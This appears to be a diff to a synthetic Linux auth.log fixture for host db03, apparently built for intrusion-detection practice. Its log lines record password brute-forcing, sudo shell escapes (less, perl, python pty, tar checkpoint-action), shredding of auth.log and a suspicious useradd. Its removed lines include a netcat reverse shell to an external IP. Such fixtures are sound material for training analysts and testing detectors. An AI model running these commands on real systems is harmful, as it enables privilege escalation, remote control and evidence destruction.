@@ -39,21 +39,6 @@ Dec 19 02:02:25 db03 sudo:     mert : TTY=pts/0 ; PWD=/home/mert ; USER=root ; C
 Dec 19 02:10:00 db03 sshd[2803]: Accepted password for support from 203.0.113.88 port 44035 ssh2
 Dec 19 02:11:00 db03 sudo:  support : TTY=pts/0 ; PWD=/home/support ; USER=root ; COMMAND=/usr/bin/python3 -c import pty; pty.spawn('/bin/bash')
 Dec 19 02:11:25 db03 sudo:  support : TTY=pts/0 ; PWD=/home/support ; USER=root ; COMMAND=/usr/bin/shred /var/log/auth.log
-Dec 19 03:00:00 db03 sshd[6486]: Failed password for ops from 203.0.113.89 port 33939 ssh2
-Dec 19 03:00:01 db03 sshd[7915]: Failed password for ops from 203.0.113.89 port 42164 ssh2
-Dec 19 03:00:02 db03 sshd[5862]: Failed password for ops from 203.0.113.89 port 54996 ssh2
-Dec 19 03:00:03 db03 sshd[6598]: Failed password for ops from 203.0.113.89 port 38344 ssh2
-Dec 19 03:00:04 db03 sshd[6623]: Failed password for ops from 203.0.113.89 port 43695 ssh2
-Dec 19 03:00:05 db03 sshd[8802]: Failed password for ops from 203.0.113.89 port 50752 ssh2
-Dec 19 03:00:06 db03 sshd[8311]: Failed password for ops from 203.0.113.89 port 51741 ssh2
-Dec 19 03:00:07 db03 sshd[5562]: Failed password for ops from 203.0.113.89 port 36410 ssh2
-Dec 19 03:00:08 db03 sshd[6747]: Failed password for ops from 203.0.113.89 port 54479 ssh2
-Dec 19 03:00:09 db03 sshd[2629]: Failed password for ops from 203.0.113.89 port 53741 ssh2
-Dec 19 03:00:10 db03 sshd[7712]: Failed password for ops from 203.0.113.89 port 51793 ssh2
-Dec 19 03:00:11 db03 sshd[3087]: Failed password for ops from 203.0.113.89 port 42337 ssh2
-Dec 19 03:00:12 db03 sshd[1919]: Accepted password for ops from 203.0.113.89 port 35079 ssh2
-Dec 19 03:05:00 db03 sshd[4848]: Accepted publickey for ops from 10.7.0.4 port 53930 ssh2
-Dec 19 03:06:00 db03 sudo:      ops : TTY=pts/0 ; PWD=/home/ops ; USER=root ; COMMAND=/usr/bin/nc 203.0.113.89 4444 -e /bin/bash
 Dec 19 08:00:00 db03 sshd[4783]: Accepted password for ftpadmin from 10.7.0.2 port 53503 ssh2
 Dec 19 08:03:00 db03 sudo: ftpadmin : TTY=pts/0 ; PWD=/home/ftpadmin ; USER=root ; COMMAND=/usr/bin/systemctl restart vsftpd
 Dec 19 09:00:00 db03 sshd[7461]: Failed password for gizem from 10.7.0.3 port 51904 ssh2
@@ -70,3 +55,44 @@ Dec 19 10:00:55 db03 sshd[4399]: Failed password for murat from 10.7.0.9 port 58
 Dec 19 10:01:06 db03 sshd[4301]: Failed password for murat from 10.7.0.9 port 36896 ssh2
 Dec 19 10:01:17 db03 sshd[1262]: Accepted password for murat from 10.7.0.9 port 52824 ssh2
 Dec 19 10:05:00 db03 sudo:    murat : TTY=pts/0 ; PWD=/home/murat ; USER=root ; COMMAND=/usr/bin/apt upgrade
+Dec 20 08:00:00 db03 sshd[501]: Accepted password for rapor from 10.7.0.20 port 40501 ssh2
+Dec 20 08:40:00 db03 sshd[501]: pam_unix(sshd:session): session closed for user rapor
+Dec 20 09:00:00 db03 sshd[502]: Accepted password for rapor from 203.0.113.120 port 40502 ssh2
+Dec 20 09:01:00 db03 sudo:    rapor : TTY=pts/1 ; PWD=/home/rapor ; USER=root ; COMMAND=/usr/bin/less /etc/hosts !/bin/sh
+Dec 20 10:00:00 db03 sshd[503]: Accepted password for ortak from 198.51.100.60 port 40503 ssh2
+Dec 20 10:05:00 db03 sshd[504]: Accepted password for ortak from 10.7.0.21 port 40504 ssh2
+Dec 20 10:07:00 db03 sudo:    ortak : TTY=pts/1 ; PWD=/home/ortak ; USER=root ; COMMAND=/usr/bin/perl -e exec '/bin/sh';
+Dec 20 11:00:00 db03 sshd[505]: Accepted password for web2 from 10.7.0.22 port 40505 ssh2
+Dec 20 11:10:00 db03 sshd[510]: Failed password for web2 from 203.0.113.121 port 40510 ssh2
+Dec 20 11:10:01 db03 sshd[511]: Failed password for web2 from 203.0.113.121 port 40511 ssh2
+Dec 20 11:10:02 db03 sshd[512]: Failed password for web2 from 203.0.113.121 port 40512 ssh2
+Dec 20 11:10:03 db03 sshd[513]: Failed password for web2 from 203.0.113.121 port 40513 ssh2
+Dec 20 11:10:04 db03 sshd[514]: Failed password for web2 from 203.0.113.121 port 40514 ssh2
+Dec 20 11:10:05 db03 sshd[515]: Failed password for web2 from 203.0.113.121 port 40515 ssh2
+Dec 20 11:10:06 db03 sshd[516]: Failed password for web2 from 203.0.113.121 port 40516 ssh2
+Dec 20 11:10:07 db03 sshd[517]: Failed password for web2 from 203.0.113.121 port 40517 ssh2
+Dec 20 11:10:08 db03 sshd[518]: Failed password for web2 from 203.0.113.121 port 40518 ssh2
+Dec 20 11:10:09 db03 sshd[519]: Failed password for web2 from 203.0.113.121 port 40519 ssh2
+Dec 20 11:10:10 db03 sshd[520]: Failed password for web2 from 203.0.113.121 port 40520 ssh2
+Dec 20 11:10:11 db03 sshd[521]: Failed password for web2 from 203.0.113.121 port 40521 ssh2
+Dec 20 11:10:12 db03 sshd[522]: Failed password for web2 from 203.0.113.121 port 40522 ssh2
+Dec 20 11:10:13 db03 sshd[523]: Failed password for web2 from 203.0.113.121 port 40523 ssh2
+Dec 20 11:10:20 db03 sshd[530]: Accepted password for web2 from 203.0.113.121 port 40530 ssh2
+Dec 20 11:12:00 db03 sudo:     web2 : TTY=pts/1 ; PWD=/home/web2 ; USER=root ; COMMAND=/usr/bin/systemctl reload nginx
+Dec 20 11:13:00 db03 sudo:     web2 : TTY=pts/1 ; PWD=/home/web2 ; USER=root ; COMMAND=/usr/bin/tar cf /dev/null x --checkpoint=1 --checkpoint-action=exec=/bin/sh
+Dec 20 13:00:00 db03 sshd[540]: Failed password for ayar from 203.0.113.122 port 40540 ssh2
+Dec 20 13:00:01 db03 sshd[541]: Failed password for ayar from 203.0.113.122 port 40541 ssh2
+Dec 20 13:00:02 db03 sshd[542]: Failed password for ayar from 203.0.113.122 port 40542 ssh2
+Dec 20 13:00:03 db03 sshd[543]: Failed password for ayar from 203.0.113.122 port 40543 ssh2
+Dec 20 13:00:04 db03 sshd[544]: Failed password for ayar from 203.0.113.122 port 40544 ssh2
+Dec 20 13:00:05 db03 sshd[545]: Failed password for ayar from 203.0.113.122 port 40545 ssh2
+Dec 20 13:00:06 db03 sshd[546]: Failed password for ayar from 203.0.113.122 port 40546 ssh2
+Dec 20 13:00:07 db03 sshd[547]: Failed password for ayar from 203.0.113.122 port 40547 ssh2
+Dec 20 13:00:08 db03 sshd[548]: Failed password for ayar from 203.0.113.122 port 40548 ssh2
+Dec 20 13:00:09 db03 sshd[549]: Failed password for ayar from 203.0.113.122 port 40549 ssh2
+Dec 20 13:00:10 db03 sshd[550]: Failed password for ayar from 203.0.113.122 port 40550 ssh2
+Dec 20 13:00:11 db03 sshd[551]: Failed password for ayar from 203.0.113.122 port 40551 ssh2
+Dec 20 13:00:20 db03 sshd[560]: Accepted password for ayar from 203.0.113.122 port 40560 ssh2
+Dec 20 13:01:00 db03 sshd[560]: pam_unix(sshd:session): session closed for user ayar
+Dec 21 09:00:00 db03 sshd[561]: Accepted password for ayar from 10.7.0.23 port 40561 ssh2
+Dec 21 09:02:00 db03 sudo:     ayar : TTY=pts/1 ; PWD=/home/ayar ; USER=root ; COMMAND=/usr/sbin/useradd -m yedek
